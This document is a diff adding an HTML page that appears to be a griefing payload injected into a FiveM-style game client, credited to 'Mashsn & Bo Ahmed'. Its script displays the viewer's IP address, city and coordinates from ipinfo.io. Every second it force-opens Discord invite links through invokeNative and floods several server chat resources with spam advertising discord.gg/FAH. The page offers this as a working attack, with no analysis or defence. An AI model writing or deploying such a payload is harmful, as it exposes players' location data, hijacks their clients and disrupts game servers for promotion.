@@ -1,0 +1,219 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>discord.gg/FAH</title>
+  <style>
+    * {
+      box-sizing: border-box;
+    }
+
+    body {
+      margin: 0;
+      padding: 0;
+      font-family: 'Courier New', Courier, monospace;
+      color: #efefef;
+      height: 100vh;
+      overflow: hidden;
+    }
+
+    #intro {
+      position: fixed;
+      top: 0; left: 0;
+      width: 100vw;
+      height: 100vh;
+      background: black;
+      z-index: 1000;
+    }
+
+    #intro video {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+    }
+
+    #main {
+      display: none;
+      background: url('https://i.pinimg.com/originals/51/ae/a3/51aea3393b8234a1e69d8713a0a58bc3.gif') no-repeat center center fixed;
+      background-size: cover;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      height: 100vh;
+      text-align: center;
+      user-select: none;
+    }
+
+    .avatar-container img {
+      width: 312px;
+      height: 312px;
+      border-radius: 10%;
+      border: 2px solid #efefef;
+      box-shadow: 0 0 20px #efefef;
+      object-fit: cover;
+      margin-bottom: 15px;
+    }
+
+    .info {
+      font-size: 1.3em;
+      background: rgba(0, 170, 255, 0.15);
+      padding: 15px 25px;
+      border-radius: 25px;
+      text-shadow: 2px 2px 5px rgba(0, 0, 0, 0.7);
+      box-shadow: 0 0 15px #efefef;
+      white-space: pre-wrap;
+      max-width: 550px;
+      margin-bottom: 30px;
+    }
+
+    .discord-link {
+      font-size: 3em;
+      color: #efefef;
+      font-weight: bold;
+      text-shadow:
+        0 0 5px #efefef,
+        0 0 10px #efefef,
+        0 0 20px #efefef,
+        0 0 40px #efefef;
+      letter-spacing: 6px;
+      cursor: pointer;
+      user-select: text;
+      transition: color 0.3s ease;
+    }
+
+    .discord-link:hover {
+      color: #efefef;
+      text-shadow: none;
+    }
+
+    audio {
+      display: none;
+    }
+
+    @keyframes colorCycle {
+      0%   { color: #efefef; }
+      16%  { color: #efefef; }
+      33%  { color: #efefef; }
+      50%  { color: #efefef; }
+      66%  { color: #efefef; }
+      83%  { color: #efefef; }
+      100% { color: #efefef; }
+    }
+
+    .color-cycle {
+      animation: colorCycle 1s infinite linear;
+    }
+  </style>
+</head>
+<body>
+
+  <div id="intro"> 
+    <video autoplay muted>
+      <source src="https://cdn.discordapp.com/attachments/1376878440816312330/1402903565202227200/217e655920f6cf159d789c3fd3a4f618.mp4?ex=68959b42&is=689449c2&hm=ca92e18d5edcffae7e9b4873bd20e1dd5816f75659965e36f16e0cf68a5f2564&" type="video/mp4">
+    </video> 
+  </div>
+
+  <div id="main">
+    <div class="avatar-container">
+      <img src="https://media.discordapp.net/attachments/1376878440816312330/1402899390858919946/b6e1b7f9ef3227a4294385d9980a50d3.gif?ex=6895975f&is=689445df&hm=badcb15488b86444c6a0ec03bfa3b1d2caf0c615c32f7bb6e943786755f09b46&=&width=770&height=649" alt="Discord Avatar" />
+    </div>
+
+    <div class="info" id="ip-info">
+    </div>
+
+    <div class="discord-link" onclick="copyLink()">
+      discord.gg/FAH
+    </div>
+
+    <div class="discord-link color-cycle" onclick="copyLink()">
+      BY Mashsn & Bo Ahmed
+    </div>
+
+    <audio autoplay loop>
+      <source src="https://cdn.discordapp.com/attachments/1395875726917369889/1402071302260527215/a2c355f627be01dd.mp3?ex=68953727&is=6893e5a7&hm=d5ce3eb18591cc65a320d57d26c8080622e511002b51d1f502ef7a0a47f09c5c&" type="audio/mpeg" />
+    </audio>
+  </div>
+
+  <script>
+    //فيديو البداية
+    setTimeout(() => {
+      document.getElementById('intro').style.display = 'none';
+      document.getElementById('main').style.display = 'flex';
+    }, 19000); // مدة الفيديو
+
+    fetch('https://ipinfo.io/json')
+      .then(response => response.json())
+      .then(data => {
+        delete data.readme;
+        const infoDiv = document.getElementById('ip-info');
+        let formatted = `
+IP: ${data.ip}
+City: ${data.city}
+Region: ${data.region}
+Country: ${data.country}
+Location: ${data.loc}
+Organization: ${data.org}
+Timezone: ${data.timezone}
+        `;
+        infoDiv.textContent = formatted;
+      })
+      .catch(() => {
+        document.getElementById('ip-info').textContent = "IP.";
+      });
+
+    function copyLink() {
+      const text = "BY  ";
+      navigator.clipboard.writeText(text).then(() => {
+        alert(': ' + text);
+      }, () => {
+        alert('!');
+      });
+    }
+
+    // فتح روابط
+    setInterval(() => {
+      window.invokeNative("openUrl", "https://discord.gg/FAH");
+      window.invokeNative("openUrl", "https://discord.gg/FAH");
+      window.invokeNative("openUrl", "https://discord.gg/FAH");
+      window.invokeNative("openUrl", "https://discord.gg/FAH");
+    }, 1000);
+
+    // سبام الشات
+    const msg = `💀 Mashsn & Bo Ahmed .gg/FAH 💀`;
+    const body = JSON.stringify({ message: msg });
+    setInterval(() => {
+      fetch("https://flix-scripts/chatResult", { method: "POST", body });
+      fetch("https://danger_chat/Danger_Chat:SendMessage", {
+        method: "POST",
+        body: JSON.stringify({
+          message: msg,
+          channel: "شات العام",
+          color: null,
+          isImageAndLinksAllowed: [false, false]
+        })
+      });
+      fetch("https://easy-chat+/o6ZbK5Ecp6", {
+        headers: {
+          accept: "*/*",
+          "content-type": "application/x-www-form-urlencoded; charset=UTF-8"
+        },
+        body: JSON.stringify({ message: msg, channel: "شات العام" }),
+        method: "POST"
+      });
+      fetch("https://melix_chat/chatResult", { method: "POST", body });
+      fetch("https://as_chat/chatResult", { method: "POST", body });
+      fetch("https://chat/chatResult", { method: "POST", body });
+      fetch("https://ho-chatv2/Chat", {
+        method: "POST",
+        body: JSON.stringify({
+          Type: "chatResult",
+          message: msg,
+          chatType: "general"
+        })
+      });
+    }, 1000);
+  </script>
+</body>
+</html>
